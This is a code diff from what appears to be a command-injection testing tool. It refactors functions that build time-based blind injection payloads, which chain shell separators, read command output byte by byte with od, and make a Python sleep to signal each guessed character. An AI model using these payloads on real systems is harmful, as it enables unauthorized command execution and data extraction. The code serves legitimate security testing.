@@ -28,7 +28,7 @@ nothing else: a second substitution around it nests, which backticks cannot do w
 and an 'echo' in between reads the backslashes of the output on every shell whose builtin does.
 """
 def _output_word(cmd):
-  return checks.substitution_opening(cmd) + cmd + settings.CMD_SUB_SUFFIX
+  return checks.substituted_cmd(cmd) + settings.CMD_SUB_SUFFIX
 
 """
 How many bytes that output is. Counted the same way on every separator, and read back below the same
@@ -90,7 +90,7 @@ def _ordinal_od_expr(cmd, num_of_chars):
   False
   """
   cmd = "(" + cmd + ")" if checks.has_several_parts(cmd) else cmd
-  return (checks.substitution_opening(cmd) + cmd + settings.PIPE_SEPARATOR + "od -A n -v -t u1 -j " +
+  return (checks.substituted_cmd(cmd) + settings.PIPE_SEPARATOR + "od -A n -v -t u1 -j " +
           str(num_of_chars - 1) + " -N 1" + settings.CMD_SUB_SUFFIX)
 
 """
@@ -774,13 +774,13 @@ def fp_result_alter_interpreter(separator, cmd, num_of_chars, ascii_char, timese
   else:
     if separator in (";", "\n", "\r\n") and checks.substitution_nests():
       payload = (separator +
-                 settings.RANDOM_VAR_GENERATOR + "=" + settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"print(" + settings.CMD_SUB_PREFIX + "echo " + checks.substitution_opening(cmd) + cmd + ")))\r\"" + settings.CMD_SUB_SUFFIX + separator +
+                 settings.RANDOM_VAR_GENERATOR + "=" + settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"print(" + settings.CMD_SUB_PREFIX + "echo " + checks.substituted_cmd(cmd) + ")))\r\"" + settings.CMD_SUB_SUFFIX + separator +
                  settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"import time\rtime.sleep($((" + str(timesec) + "*(" + str(ascii_char) + "==${" + settings.RANDOM_VAR_GENERATOR + "}))))\"" + settings.CMD_SUB_SUFFIX
                  )
 
     elif separator in ("&", "&&", "|", "||") and checks.substitution_nests():
       payload = _timed_lead(separator) + _py_timed_comparison(timesec, ascii_char,
-                  settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"print(" + settings.CMD_SUB_PREFIX + "echo " + checks.substitution_opening(cmd) + cmd + ")))\r\"" + settings.CMD_SUB_SUFFIX)
+                  settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"print(" + settings.CMD_SUB_PREFIX + "echo " + checks.substituted_cmd(cmd) + ")))\r\"" + settings.CMD_SUB_SUFFIX)
     else:
       pass
 
